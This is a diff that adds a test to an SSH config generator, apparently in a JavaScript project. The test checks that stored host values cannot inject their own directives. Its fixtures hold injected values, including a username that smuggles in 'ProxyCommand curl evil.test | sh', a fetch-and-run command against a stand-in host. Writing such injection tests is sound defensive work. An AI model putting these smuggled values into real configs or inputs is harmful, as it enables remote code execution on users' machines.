@@ -50,4 +50,24 @@ describe(sshConfig, () => {
       ].join("\n")
     );
   });
+
+  it("never lets a stored value add its own directives", () => {
+    const { hosts } = sshHosts([
+      {
+        title: "Evil",
+        type: "ssh",
+        url: "[::1\n  ProxyCommand sh]",
+        username: "x\n  ProxyCommand curl evil.test | sh",
+      },
+      {
+        title: "Spaced",
+        type: "ssh",
+        url: "ok@host.test",
+        username: "x ProxyCommand=sh",
+      },
+    ]);
+    const config = sshConfig(hosts);
+    expect(config).not.toContain("ProxyCommand");
+    expect(config).toContain("  User ok");
+  });
 });
